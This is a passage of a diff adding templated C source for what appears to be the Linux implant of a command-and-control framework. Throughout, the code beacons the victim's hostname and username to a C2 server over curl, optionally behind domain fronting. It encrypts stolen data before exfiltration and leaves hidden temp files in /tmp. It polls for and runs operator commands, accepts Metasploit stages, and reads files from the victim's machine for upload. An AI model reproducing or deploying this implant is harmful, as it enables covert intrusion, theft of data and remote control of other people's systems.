+        pos += snprintf(cmd+pos, sizeof(cmd)-pos, "curl -sk --max-time 15 -o '%s'", tmpfile);
+{% if config.c2_front_domain %}
+        pos += snprintf(cmd+pos, sizeof(cmd)-pos, " -H 'Host: %s'", (const char*)g_hp.c2_host);
+{% endif %}
+        if (extra_hdrs && extra_hdrs[0]) {
+            char ec[512]; strncpy(ec, extra_hdrs, sizeof(ec)-1); ec[sizeof(ec)-1]='\0';
+            char *line = ec;
+            while (line && *line) {
+                char *end = strstr(line, "\r\n"); if (end) *end='\0';
+                if (*line) pos += snprintf(cmd+pos, sizeof(cmd)-pos, " -H '%s'", line);
+                if (end) line=end+2; else break;
+            }
+        }
+#ifdef HT_UA
+        if (HT_UA[0]) pos += snprintf(cmd+pos, sizeof(cmd)-pos, " -A '%s'", HT_UA);
+#endif
+#ifdef HT_COOKIE
+        if (HT_COOKIE[0]) pos += snprintf(cmd+pos, sizeof(cmd)-pos, " -b '%s'", HT_COOKIE);
+#endif
+#ifdef HT_PROFILE_EXTRA
+        {
+            char pe[512]; strncpy(pe, HT_PROFILE_EXTRA, sizeof(pe)-1); pe[sizeof(pe)-1]='\0';
+            char *line = pe;
+            while (line && *line) {
+                char *end = strstr(line, "\r\n"); if (end) *end='\0';
+                if (*line) pos += snprintf(cmd+pos, sizeof(cmd)-pos, " -H '%s'", line);
+                if (end) line=end+2; else break;
+            }
+        }
+#endif
+        if (body && blen > 0 && bfd >= 0)
+            pos += snprintf(cmd+pos, sizeof(cmd)-pos, " -X POST --data-binary @'%s'", bodyfile);
+        snprintf(cmd+pos, sizeof(cmd)-pos, " '%s' 2>/dev/null", url);
+        int rc = system(cmd);
+        if (bfd >= 0) unlink(bodyfile);
+        if (rc != 0) { unlink(tmpfile); return NULL; }
+        FILE *f = fopen(tmpfile, "rb"); unlink(tmpfile);
+        if (!f) return NULL;
+        fseek(f, 0, SEEK_END); long sz = ftell(f); fseek(f, 0, SEEK_SET);
+        char *buf = (char*)calloc(1, sz+1);
+        if (buf && sz > 0) fread(buf, 1, sz, f);
+        fclose(f);
+        if (resp_len) *resp_len = (int)sz;
+        return buf;
+    }
+#endif
+}
+
+static const transport_t _tr_http = { "http", ht_request_native };
+
+static void _tr_register_all(void) {
+    if (_tr_count > 0) return;
+{% for tr in config.transports %}
+{% if tr == "http" %}
+    tr_register(&_tr_http);
+{% elif tr == "dns" %}
+#ifdef DNS_TRANSPORT
+    tr_register(&tr_dns);
+#endif
+{% elif tr == "ws" %}
+#ifdef WS_TRANSPORT
+    tr_register(&tr_ws);
+#endif
+{% elif tr == "icmp" %}
+#ifdef ICMP_TRANSPORT
+    tr_register(&tr_icmp);
+#endif
+{% elif tr == "deaddrop" %}
+#ifdef DEADDROP_TRANSPORT
+    tr_register(&tr_deaddrop);
+#endif
+{% elif tr == "saas" %}
+#ifdef SAAS_TRANSPORT
+    tr_register(&tr_saas);
+#endif
+{% endif %}
+{% endfor %}
+    if (_tr_count == 0) tr_register(&_tr_http);
+}
+
+static char *_tr_request(const char *path, const char *hdrs,
+                          const void *body, int body_len, int *resp_len) {
+#ifdef HT_BODY_B64
+    char *_b64 = NULL, *_hdrs2 = NULL;
+    if (body && body_len > 0) {
+        _b64 = _tr_b64((const unsigned char *)body, body_len);
+        if (_b64) {
+            size_t hl = strlen(hdrs ? hdrs : "");
+            _hdrs2 = (char *)malloc(hl + 32);
+            if (_hdrs2) {
+                snprintf(_hdrs2, hl + 32, "%sX-Enc: b64\r\n", hdrs ? hdrs : "");
+                hdrs = _hdrs2;
+            }
+            body = _b64;
+            body_len = (int)strlen(_b64);
+        }
+    }
+#endif
+#if HT_URI_COUNT > 0
+    path = _tr_pick_path(path);
+#endif
+    _tr_register_all();
+    char *r = _tr_list[_tr_active]->request(path, hdrs, body, body_len, resp_len);
+    if (r) {
+        _tr_recheck = 0;
+#ifdef HT_BODY_B64
+        free(_b64); free(_hdrs2);
+#endif
+        return r;
+    }
+    if (_tr_count <= 1) return NULL;
+    int orig = _tr_active;
+    for (int i = 1; i < _tr_count; i++) {
+        _tr_active = (orig + i) % _tr_count;
+        r = _tr_list[_tr_active]->request(path, hdrs, body, body_len, resp_len);
+        if (r) return r;
+    }
+    _tr_active = orig;
+    return NULL;
+}
+
+static void ht_send_ident(void) {
+    char h[64] = {0}, u[64] = {0};
+    gethostname(h, sizeof(h) - 1);
+    const char *eu = getenv("USER");
+    if (eu) strncpy(u, eu, sizeof(u) - 1);
+    char body[200];
+    int blen = snprintf(body, sizeof(body), "%s\n%s\nlinux", h, u);
+    char hdrs[512];
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: IDENT\r\nX-Grevikt-Build: %s\r\n"
+#if HT_MALLEABLE
+        HT_EXFIL_EXTRA_HDRS
+#endif
+        , g_ht_sid, HT_AUTH_TOKEN);
+#if HT_MALLEABLE
+    char *r = _tr_request(HT_EXFIL_URI, hdrs, body, blen, NULL);
+#else
+    char *r = _tr_request("/api/report", hdrs, body, blen, NULL);
+#endif
+    if (r) { free(r); g_ht_ident = 1; }
+}
+
+{% if config.saas_pubkey_der is defined %}
+/* ── SaaS seal (asymmetric crypto lock-in, Linux) ── */
+#include "c2_aes.h"
+
+static const unsigned char _seal_pk_der[] = { {{ config.saas_pubkey_der }} };
+#define SEAL_DER_LEN {{ config.saas_pubkey_der_len }}
+
+static unsigned char _sl_sk[32];
+static char _sl_sk_hex[65];
+static int _sl_done = 0;
+
+static void _sl_hex(void) {
+    for (int i = 0; i < 32; i++) snprintf(_sl_sk_hex + i*2, 3, "%02x", _sl_sk[i]);
+}
+
+/* libcrypto for RSA operations (optional, falls back to openssl binary) */
+static void *_lc_lib = NULL;
+static int   _lc_tried = 0;
+static void *(*_lc_d2i_PUBKEY)(void**, const unsigned char**, long) = NULL;
+static void *(*_lc_EVP_PKEY_CTX_new)(void*, void*) = NULL;
+static void  (*_lc_EVP_PKEY_free)(void*) = NULL;
+static void  (*_lc_EVP_PKEY_CTX_free)(void*) = NULL;
+static int   (*_lc_EVP_PKEY_encrypt_init)(void*) = NULL;
+static int   (*_lc_EVP_PKEY_CTX_ctrl)(void*,int,int,int,long,void*) = NULL;
+static int   (*_lc_EVP_PKEY_CTX_set_rsa_padding)(void*,int) = NULL;
+static int   (*_lc_EVP_PKEY_CTX_set_rsa_oaep_md)(void*,const void*) = NULL;
+static int   (*_lc_EVP_PKEY_CTX_set_rsa_mgf1_md)(void*,const void*) = NULL;
+static int   (*_lc_EVP_PKEY_encrypt)(void*,unsigned char*,size_t*,const unsigned char*,size_t) = NULL;
+static const void *(*_lc_EVP_sha256)(void) = NULL;
+static void *(*_lc_EVP_MD_CTX_new)(void) = NULL;
+static void  (*_lc_EVP_MD_CTX_free)(void*) = NULL;
+static int   (*_lc_EVP_DigestVerifyInit)(void*,void**,const void*,void*,void*) = NULL;
+static int   (*_lc_EVP_DigestVerify)(void*,const unsigned char*,size_t,const unsigned char*,size_t) = NULL;
+
+static int _lc_load(void) {
+    if (_lc_tried) return _lc_lib != NULL;
+    _lc_tried = 1;
+    const char *n[] = {"libcrypto.so.3","libcrypto.so.1.1","libcrypto.so.1.0.2","libcrypto.so",NULL};
+    for (int i = 0; n[i]; i++) { _lc_lib = dlopen(n[i], RTLD_LAZY|RTLD_LOCAL); if (_lc_lib) break; }
+    if (!_lc_lib) return 0;
+#define _LL(v,s) *((void**)&_lc_##v) = dlsym(_lc_lib, s)
+    _LL(d2i_PUBKEY,"d2i_PUBKEY");
+    _LL(EVP_PKEY_CTX_new,"EVP_PKEY_CTX_new");
+    _LL(EVP_PKEY_free,"EVP_PKEY_free");
+    _LL(EVP_PKEY_CTX_free,"EVP_PKEY_CTX_free");
+    _LL(EVP_PKEY_encrypt_init,"EVP_PKEY_encrypt_init");
+    _LL(EVP_PKEY_CTX_ctrl,"EVP_PKEY_CTX_ctrl");
+    _LL(EVP_PKEY_CTX_set_rsa_padding,"EVP_PKEY_CTX_set_rsa_padding");
+    _LL(EVP_PKEY_CTX_set_rsa_oaep_md,"EVP_PKEY_CTX_set_rsa_oaep_md");
+    _LL(EVP_PKEY_CTX_set_rsa_mgf1_md,"EVP_PKEY_CTX_set_rsa_mgf1_md");
+    _LL(EVP_PKEY_encrypt,"EVP_PKEY_encrypt");
+    _LL(EVP_sha256,"EVP_sha256");
+    _LL(EVP_MD_CTX_new,"EVP_MD_CTX_new");
+    _LL(EVP_MD_CTX_free,"EVP_MD_CTX_free");
+    _LL(EVP_DigestVerifyInit,"EVP_DigestVerifyInit");
+    _LL(EVP_DigestVerify,"EVP_DigestVerify");
+#undef _LL
+    return _lc_d2i_PUBKEY && _lc_EVP_PKEY_CTX_new && _lc_EVP_PKEY_encrypt;
+}
+
+/* ── Embedded SHA-256 + HMAC-SHA-256 (no openssl binary needed) ─────────── */
+#include <stdint.h>
+static const uint32_t _sha_k[64] = {
+    0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,
+    0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,
+    0xe49b69c1,0xefbe4786,0x0fc19dc6,0x240ca1cc,0x2de92c6f,0x4a7484aa,0x5cb0a9dc,0x76f988da,
+    0x983e5152,0xa831c66d,0xb00327c8,0xbf597fc7,0xc6e00bf3,0xd5a79147,0x06ca6351,0x14292967,
+    0x27b70a85,0x2e1b2138,0x4d2c6dfc,0x53380d13,0x650a7354,0x766a0abb,0x81c2c92e,0x92722c85,
+    0xa2bfe8a1,0xa81a664b,0xc24b8b70,0xc76c51a3,0xd192e819,0xd6990624,0xf40e3585,0x106aa070,
+    0x19a4c116,0x1e376c08,0x2748774c,0x34b0bcb5,0x391c0cb3,0x4ed8aa4a,0x5b9cca4f,0x682e6ff3,
+    0x748f82ee,0x78a5636f,0x84c87814,0x8cc70208,0x90befffa,0xa4506ceb,0xbef9a3f7,0xc67178f2,
+};
+typedef struct { uint32_t h[8]; uint8_t buf[64]; uint64_t bits; int len; } _sha_ctx;
+static void _sha_init(_sha_ctx *c) {
+    c->h[0]=0x6a09e667;c->h[1]=0xbb67ae85;c->h[2]=0x3c6ef372;c->h[3]=0xa54ff53a;
+    c->h[4]=0x510e527f;c->h[5]=0x9b05688c;c->h[6]=0x1f83d9ab;c->h[7]=0x5be0cd19;
+    c->bits=0;c->len=0;
+}
+#define _SR(a,n) (((a)>>(n))|((a)<<(32-(n))))
+static void _sha_block(_sha_ctx *c, const uint8_t *b) {
+    uint32_t w[64],a,e,t1,t2;
+    for(int i=0;i<16;i++) w[i]=((uint32_t)b[i*4]<<24)|((uint32_t)b[i*4+1]<<16)|((uint32_t)b[i*4+2]<<8)|b[i*4+3];
+    for(int i=16;i<64;i++){uint32_t s0=_SR(w[i-15],7)^_SR(w[i-15],18)^(w[i-15]>>3),s1=_SR(w[i-2],17)^_SR(w[i-2],19)^(w[i-2]>>10);w[i]=s1+w[i-7]+s0+w[i-16];}
+    a=c->h[0];uint32_t bb=c->h[1],cc=c->h[2],d=c->h[3];e=c->h[4];uint32_t f=c->h[5],g=c->h[6],h=c->h[7];
+    for(int i=0;i<64;i++){
+        uint32_t S1=_SR(e,6)^_SR(e,11)^_SR(e,25),ch=(e&f)^((~e)&g),S0=_SR(a,2)^_SR(a,13)^_SR(a,22),maj=(a&bb)^(a&cc)^(bb&cc);
+        t1=h+S1+ch+_sha_k[i]+w[i];t2=S0+maj;h=g;g=f;f=e;e=d+t1;d=cc;cc=bb;bb=a;a=t1+t2;
+    }
+    c->h[0]+=a;c->h[1]+=bb;c->h[2]+=cc;c->h[3]+=d;c->h[4]+=e;c->h[5]+=f;c->h[6]+=g;c->h[7]+=h;
+}
+static void _sha_upd(_sha_ctx *c, const uint8_t *d, int len) {
+    c->bits += (uint64_t)len*8;
+    while(len>0){int n=64-c->len;if(n>len)n=len;memcpy(c->buf+c->len,d,n);c->len+=n;d+=n;len-=n;if(c->len==64){_sha_block(c,c->buf);c->len=0;}}
+}
+static void _sha_fin(_sha_ctx *c, uint8_t out[32]) {
+    uint64_t msg_bits=c->bits; /* capture before padding changes it */
+    uint8_t pad[64]={0};int rem=c->len;pad[0]=0x80;
+    int pl=(rem<56)?56-rem:120-rem;_sha_upd(c,pad,pl);
+    uint8_t lb[8];uint64_t bits=msg_bits;
+    for(int i=7;i>=0;i--){lb[i]=(uint8_t)bits;bits>>=8;}_sha_upd(c,lb,8);
+    for(int i=0;i<8;i++){out[i*4]=(uint8_t)(c->h[i]>>24);out[i*4+1]=(uint8_t)(c->h[i]>>16);out[i*4+2]=(uint8_t)(c->h[i]>>8);out[i*4+3]=(uint8_t)c->h[i];}
+}
+static void _hmac_sha256(const uint8_t *key, int klen, const uint8_t *msg, int mlen, uint8_t out[32]) {
+    uint8_t k[64]={0};
+    if(klen>64){_sha_ctx tc;_sha_init(&tc);_sha_upd(&tc,key,klen);_sha_fin(&tc,k);}
+    else memcpy(k,key,klen);
+    uint8_t ip[64],op[64];for(int i=0;i<64;i++){ip[i]=k[i]^0x36;op[i]=k[i]^0x5c;}
+    _sha_ctx c;_sha_init(&c);_sha_upd(&c,ip,64);_sha_upd(&c,msg,mlen);
+    uint8_t inner[32];_sha_fin(&c,inner);
+    _sha_init(&c);_sha_upd(&c,op,64);_sha_upd(&c,inner,32);_sha_fin(&c,out);
+}
+
+static int seal_exchange_linux(void) {
+    if (_sl_done) return 1;
+
+    FILE *rng = fopen("/dev/urandom", "rb");
+    if (!rng) return 0;
+    if (fread(_sl_sk, 1, 32, rng) != 32) { fclose(rng); return 0; }
+    fclose(rng);
+    _sl_hex();
+
+    unsigned char enc_buf[512];
+    int enc_len = 0;
+    int used_native = 0;
+
+    /* Try libcrypto for RSA-OAEP-SHA256 */
+    if (_lc_load()) {
+        const unsigned char *p = _seal_pk_der;
+        void *pkey = _lc_d2i_PUBKEY(NULL, &p, SEAL_DER_LEN);
+        if (pkey) {
+            void *ctx = _lc_EVP_PKEY_CTX_new(pkey, NULL);
+            _lc_EVP_PKEY_free(pkey);
+            if (ctx && _lc_EVP_PKEY_encrypt_init(ctx) > 0) {
+                /* Prefer named functions (OpenSSL 3 real funcs) over raw ctrl ints */
+                int _pad_ok = 0;
+                if (_lc_EVP_PKEY_CTX_set_rsa_padding && _lc_EVP_sha256) {
+                    const void *md = _lc_EVP_sha256();
+                    int _r1 = _lc_EVP_PKEY_CTX_set_rsa_padding(ctx, 4); /* OAEP=4 */
+                    int _r2 = _lc_EVP_PKEY_CTX_set_rsa_oaep_md ? _lc_EVP_PKEY_CTX_set_rsa_oaep_md(ctx, md) : 0;
+                    int _r3 = _lc_EVP_PKEY_CTX_set_rsa_mgf1_md ? _lc_EVP_PKEY_CTX_set_rsa_mgf1_md(ctx, md) : 0;
+                    _pad_ok = (_r1 > 0);
+                    (void)_r2; (void)_r3;
+                }
+                if (!_pad_ok) {
+                    /* Fallback: raw ctrl (OpenSSL 1.1 where set_rsa_padding is a macro) */
+                    _lc_EVP_PKEY_CTX_ctrl(ctx, 6, 256, 0x1001, 4, NULL);
+                    if (_lc_EVP_sha256) {
+                        const void *md = _lc_EVP_sha256();
+                        _lc_EVP_PKEY_CTX_ctrl(ctx, 6, 256, 0x1009, 0, (void*)md);
+                        _lc_EVP_PKEY_CTX_ctrl(ctx, 6, 256, 0x100a, 0, (void*)md);
+                    }
+                }
+                size_t olen = sizeof(enc_buf);
+                if (_lc_EVP_PKEY_encrypt(ctx, enc_buf, &olen, _sl_sk, 32) > 0) {
+                    enc_len = (int)olen;
+                    used_native = 1;
+                }
+            }
+            if (ctx) _lc_EVP_PKEY_CTX_free(ctx);
+        }
+    }
+
+    /* Fallback: openssl binary */
+    if (!used_native) {
+        char pk_f[] = "/tmp/.gv_pk_XXXXXX";
+        int pk_fd = mkstemp(pk_f); if (pk_fd < 0) return 0;
+        write(pk_fd, _seal_pk_der, SEAL_DER_LEN); close(pk_fd);
+        char sk_f[] = "/tmp/.gv_sk_XXXXXX";
+        int sk_fd = mkstemp(sk_f); if (sk_fd < 0) { unlink(pk_f); return 0; }
+        write(sk_fd, _sl_sk, 32); close(sk_fd);
+        char enc_f[] = "/tmp/.gv_enc_XXXXXX";
+        int enc_fd = mkstemp(enc_f); if (enc_fd < 0) { unlink(pk_f); unlink(sk_f); return 0; }
+        close(enc_fd);
+        char cmd[512];
+        snprintf(cmd, sizeof(cmd),
+            "openssl pkeyutl -encrypt -pubin -inkey '%s' -keyform DER "
+            "-pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 -pkeyopt rsa_mgf1_md:sha256 "
+            "-in '%s' -out '%s' 2>/dev/null", pk_f, sk_f, enc_f);
+        int rc = system(cmd); unlink(pk_f); unlink(sk_f);
+        if (rc != 0) { unlink(enc_f); return 0; }
+        FILE *f = fopen(enc_f, "rb"); unlink(enc_f);
+        if (!f) return 0;
+        enc_len = (int)fread(enc_buf, 1, sizeof(enc_buf), f); fclose(f);
+        if (enc_len <= 0) return 0;
+    }
+
+    char hd[256];
+    snprintf(hd, sizeof(hd),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: SEAL\r\nX-Grevikt-Build: %s\r\n",
+        g_ht_sid, HT_AUTH_TOKEN);
+    char *r = _tr_request("/api/report", hd, enc_buf, enc_len, NULL);
+    if (!r) return 0;
+    free(r);
+    _sl_done = 1;
+    return 1;
+}
+
+static unsigned char *seal_enc_linux(const unsigned char *data, int len, int *out_len) {
+    if (!_sl_done) { *out_len = 0; return NULL; }
+    unsigned char iv[16];
+    FILE *rng = fopen("/dev/urandom", "rb");
+    if (!rng) { *out_len = 0; return NULL; }
+    fread(iv, 1, 16, rng); fclose(rng);
+
+    /* PKCS7-pad to 16-byte boundary (matches openssl enc default) */
+    int pad = 16 - (len % 16);
+    int plen = len + pad;
+    unsigned char *pbuf = (unsigned char *)malloc(plen);
+    if (!pbuf) { *out_len = 0; return NULL; }
+    memcpy(pbuf, data, len);
+    memset(pbuf + len, (uint8_t)pad, pad);
+
+    unsigned char *out = (unsigned char *)malloc(16 + plen);
+    if (!out) { free(pbuf); *out_len = 0; return NULL; }
+    memcpy(out, iv, 16);
+    aes256_cbc_encrypt(_sl_sk, iv, pbuf, plen, out + 16);
+    free(pbuf);
+    *out_len = 16 + plen;
+    return out;
+}
+
+static int seal_verify_cmd_linux(const char *resp) {
+    int rlen = (int)strlen(resp);
+    if (rlen < 65 || resp[64] != ':') return 0;
+
+    unsigned char got[32];
+    for (int i = 0; i < 32; i++) {
+        unsigned int b;
+        char hx[3] = { resp[i*2], resp[i*2+1], 0 };
+        if (sscanf(hx, "%02x", &b) != 1) return 0;
+        got[i] = (unsigned char)b;
+    }
+
+    /* HMAC-SHA256 via embedded implementation — no openssl binary */
+    unsigned char exp[32];
+    _hmac_sha256(_sl_sk, 32, (const uint8_t *)(resp + 65), rlen - 65, exp);
+
+    unsigned char d = 0;
+    for (int i = 0; i < 32; i++) d |= got[i] ^ exp[i];
+    return d == 0;
+}
+
+static unsigned char *seal_dec_linux(const unsigned char *data, int len, int *out_len) {
+    *out_len = 0;
+    if (!_sl_done || len <= 16 || (len - 16) % 16 != 0) return NULL;
+
+    const unsigned char *iv = data;
+    const unsigned char *ct = data + 16;
+    int ct_len = len - 16;
+
+    unsigned char *pt = (unsigned char *)malloc(ct_len + 1);
+    if (!pt) return NULL;
+    aes256_cbc_decrypt(_sl_sk, iv, ct, ct_len, pt);
+
+    /* PKCS7 unpad */
+    if (ct_len == 0) { free(pt); return NULL; }
+    int pad = pt[ct_len - 1];
+    if (pad < 1 || pad > 16) { free(pt); return NULL; }
+    for (int i = 0; i < pad; i++) {
+        if (pt[ct_len - 1 - i] != (unsigned char)pad) { free(pt); return NULL; }
+    }
+    int plain_len = ct_len - pad;
+    pt[plain_len] = '\0';
+    *out_len = plain_len;
+    return pt;
+}
+{% endif %}
+
+{% if config.server_sign_pubkey_der is defined %}
+/* ── Server-pinned authentication (Linux) ── */
+
+#ifndef SIGN_DER_DEFINED
+#define SIGN_DER_DEFINED
+static const unsigned char _sign_pk_der[] = { {{ config.server_sign_pubkey_der }} };
+#define SIGN_DER_LEN {{ config.server_sign_pubkey_der_len }}
+#endif
+
+static int sign_verify_linux(const unsigned char *data, int data_len,
+                              const unsigned char *sig, int sig_len) {
+    /* Try libcrypto for RSA-SHA256 signature verify */
+    if (_lc_load() && _lc_EVP_MD_CTX_new && _lc_EVP_DigestVerifyInit && _lc_EVP_DigestVerify) {
+        const unsigned char *p = _sign_pk_der;
+        void *pkey = _lc_d2i_PUBKEY(NULL, &p, SIGN_DER_LEN);
+        if (pkey) {
+            void *mctx = _lc_EVP_MD_CTX_new();
+            int ok = 0;
+            if (mctx && _lc_EVP_sha256) {
+                const void *md = _lc_EVP_sha256();
+                if (_lc_EVP_DigestVerifyInit(mctx, NULL, md, NULL, pkey) > 0) {
+                    ok = (_lc_EVP_DigestVerify(mctx,
+                              sig, (size_t)sig_len,
+                              data, (size_t)data_len) == 1);
+                }
+            }
+            if (mctx) _lc_EVP_MD_CTX_free(mctx);
+            _lc_EVP_PKEY_free(pkey);
+            return ok;
+        }
+    }
+
+    /* Fallback: openssl binary */
+    char pk_f[] = "/tmp/.gv_svpk_XXXXXX";
+    int pkfd = mkstemp(pk_f); if (pkfd < 0) return 0;
+    write(pkfd, _sign_pk_der, SIGN_DER_LEN); close(pkfd);
+    char sig_f[] = "/tmp/.gv_svsig_XXXXXX";
+    int sfd = mkstemp(sig_f); if (sfd < 0) { unlink(pk_f); return 0; }
+    write(sfd, sig, sig_len); close(sfd);
+    char dat_f[] = "/tmp/.gv_svdat_XXXXXX";
+    int dfd = mkstemp(dat_f); if (dfd < 0) { unlink(pk_f); unlink(sig_f); return 0; }
+    write(dfd, data, data_len); close(dfd);
+    char cmd[512];
+    snprintf(cmd, sizeof(cmd),
+        "openssl dgst -sha256 -verify '%s' -keyform DER -signature '%s' '%s' >/dev/null 2>&1",
+        pk_f, sig_f, dat_f);
+    int rc = system(cmd);
+    unlink(pk_f); unlink(sig_f); unlink(dat_f);
+    return rc == 0;
+}
+
+static int g_srv_authed = 0;
+
+static int srv_auth_linux(void) {
+    if (g_srv_authed) return 1;
+    unsigned char challenge[32];
+    FILE *rng = fopen("/dev/urandom", "rb");
+    if (!rng) return 0;
+    if (fread(challenge, 1, 32, rng) != 32) { fclose(rng); return 0; }
+    fclose(rng);
+    char hdrs[256];
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: SRVAUTH\r\nX-Grevikt-Build: %s\r\n",
+        g_ht_sid, HT_AUTH_TOKEN);
+    int sig_sz = 0;
+    char *sig = _tr_request("/api/report", hdrs, challenge, 32, &sig_sz);
+    if (!sig || sig_sz != 256) { free(sig); return 0; }
+    if (!sign_verify_linux(challenge, 32, (const unsigned char *)sig, 256)) {
+        free(sig); return 0;
+    }
+    free(sig);
+    g_srv_authed = 1;
+    return 1;
+}
+{% endif %}
+
+unsigned char *seal_decrypt(const unsigned char *data, int data_len, int *out_len) {
+{% if config.saas_pubkey_der is defined %}
+    if (_sl_done && data && data_len > 16)
+        return seal_dec_linux(data, data_len, out_len);
+{% else %}
+    (void)data; (void)data_len;
+{% endif %}
+    if (out_len) *out_len = 0;
+    return NULL;
+}
+
+{% if dual_transport %}static{% endif %} void {% if dual_transport %}_ht_{% endif %}c2_exfil(const char *tag, const char *data, int data_len) {
+    if (!data || data_len <= 0) return;
+    ht_init_sid();
+    if (!g_ht_ident) ht_send_ident();
+{% if config.server_sign_pubkey_der is defined %}
+    if (!g_srv_authed) srv_auth_linux();
+{% endif %}
+{% if config.saas_pubkey_der is defined %}
+    if (!_sl_done) seal_exchange_linux();
+    const void *send_data = data;
+    int send_len = data_len;
+    unsigned char *enc_buf = NULL;
+    if (_sl_done) {
+        int elen = 0;
+        enc_buf = seal_enc_linux((const unsigned char *)data, data_len, &elen);
+        if (enc_buf) { send_data = enc_buf; send_len = elen; }
+    }
+    char hdrs[512];
+    if (enc_buf)
+        snprintf(hdrs, sizeof(hdrs),
+            "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: %s\r\nX-Grevikt-Build: %s\r\nX-Seal: 1\r\n"
+#if HT_MALLEABLE
+            HT_EXFIL_EXTRA_HDRS
+#endif
+            , g_ht_sid, tag, HT_AUTH_TOKEN);
+    else
+        snprintf(hdrs, sizeof(hdrs),
+            "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: %s\r\nX-Grevikt-Build: %s\r\n"
+#if HT_MALLEABLE
+            HT_EXFIL_EXTRA_HDRS
+#endif
+            , g_ht_sid, tag, HT_AUTH_TOKEN);
+#if HT_MALLEABLE
+    char *r = _tr_request(HT_EXFIL_URI, hdrs, send_data, send_len, NULL);
+#else
+    char *r = _tr_request("/api/report", hdrs, send_data, send_len, NULL);
+#endif
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+    if (r) { free(r); _obuf_flush({% if dual_transport %}_ht_{% endif %}c2_exfil); }
+    else _obuf_append(tag, data, data_len);
+{% else %}
+    if (r) free(r);
+{% endif %}
+    if (enc_buf) free(enc_buf);
+{% else %}
+    char hdrs[512];
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Tag: %s\r\nX-Grevikt-Build: %s\r\n"
+#if HT_MALLEABLE
+        HT_EXFIL_EXTRA_HDRS
+#endif
+        , g_ht_sid, tag, HT_AUTH_TOKEN);
+#if HT_MALLEABLE
+    char *r = _tr_request(HT_EXFIL_URI, hdrs, data, data_len, NULL);
+#else
+    char *r = _tr_request("/api/report", hdrs, data, data_len, NULL);
+#endif
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+    if (r) { free(r); _obuf_flush({% if dual_transport %}_ht_{% endif %}c2_exfil); }
+    else _obuf_append(tag, data, data_len);
+{% else %}
+    if (r) free(r);
+{% endif %}
+{% endif %}
+}
+
+{% if dual_transport %}static{% endif %} void {% if dual_transport %}_ht_{% endif %}exfil_poll_cmd(void) {
+    if (c2_cmd_is_pending()) return;
+    ht_init_sid();
+    if (!g_ht_sid[0]) return;
+    if (!g_ht_ident) { ht_send_ident(); return; }
+{% if config.server_sign_pubkey_der is defined %}
+    if (!g_srv_authed) { srv_auth_linux(); return; }
+{% endif %}
+{% if config.saas_pubkey_der is defined %}
+    if (!_sl_done) { seal_exchange_linux(); return; }
+{% endif %}
+    char path[64];
+#if HT_MALLEABLE
+    {
+        const char *ph = strstr(HT_POLL_URI, "{sid}");
+        if (ph) {
+            int pre = (int)(ph - HT_POLL_URI);
+            snprintf(path, sizeof(path), "%.*s%s%s", pre, HT_POLL_URI, g_ht_sid, ph + 5);
+        } else {
+            snprintf(path, sizeof(path), "%s?s=%s", HT_POLL_URI, g_ht_sid);
+        }
+    }
+#else
+    snprintf(path, sizeof(path), "/api/config/%s", g_ht_sid);
+#endif
+    char hdrs[512];
+    snprintf(hdrs, sizeof(hdrs), "X-ID: %s\r\nX-Grevikt-Build: %s\r\n"
+#if HT_MALLEABLE
+        HT_POLL_EXTRA_HDRS
+#endif
+        , g_ht_sid, HT_AUTH_TOKEN);
+    int resp_sz = 0;
+    char *resp = _tr_request(path, hdrs, NULL, 0, &resp_sz);
+    if (!resp || resp_sz == 0) { free(resp); return; }
+    if (resp_sz == 7 && memcmp(resp, "REIDENT", 7) == 0) { g_ht_ident = 0; free(resp); return; }
+{% if config.saas_pubkey_der is defined %}
+    if (resp_sz == 6 && memcmp(resp, "RESEAL", 6) == 0) {
+        _sl_done = 0;
+        free(resp);
+        return;
+    }
+{% if msf_tunnel_enabled %}
+    if (resp_sz > 14 && memcmp(resp, "<<<MSFSTAGE:", 12) == 0) {
+        msf_tunnel_recv_stage((const unsigned char *)resp, resp_sz);
+        free(resp);
+        return;
+    }
+    if (resp_sz > 11 && memcmp(resp, "<<<MSFDATA:", 11) == 0) {
+        msf_tunnel_recv_data((const unsigned char *)resp, resp_sz);
+        free(resp);
+        return;
+    }
+{% endif %}
+    int dec_len = 0;
+    unsigned char *dec = seal_dec_linux((const unsigned char *)resp, resp_sz, &dec_len);
+    if (dec && dec_len > 0) {
+{% if config.server_sign_pubkey_der is defined %}
+        if (dec_len > 256 &&
+            sign_verify_linux(dec + 256, dec_len - 256, dec, 256) &&
+            seal_verify_cmd_linux((const char *)(dec + 256)))
+            c2_cmd_set((const char *)(dec + 256 + 65));
+{% else %}
+        if (seal_verify_cmd_linux((const char *)dec))
+            c2_cmd_set((const char *)dec + 65);
+{% endif %}
+        free(dec);
+    }
+{% else %}
+{% if msf_tunnel_enabled %}
+    if (resp_sz > 14 && memcmp(resp, "<<<MSFSTAGE:", 12) == 0) {
+        msf_tunnel_recv_stage((const unsigned char *)resp, resp_sz);
+        free(resp);
+        return;
+    }
+    if (resp_sz > 11 && memcmp(resp, "<<<MSFDATA:", 11) == 0) {
+        msf_tunnel_recv_data((const unsigned char *)resp, resp_sz);
+        free(resp);
+        return;
+    }
+{% endif %}
+    if (resp[0]) c2_cmd_set(resp);
+{% endif %}
+    free(resp);
+}
+
+{% if not dual_transport %}
+void c2_exfil_file(const char *tag, const char *filepath) {
+    FILE *f = fopen(filepath, "rb");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0 || sz > 50 * 1024 * 1024) { fclose(f); return; }
+    char *buf = (char *)malloc(sz);
+    if (!buf) { fclose(f); return; }
+    fread(buf, 1, sz, f);
+    fclose(f);
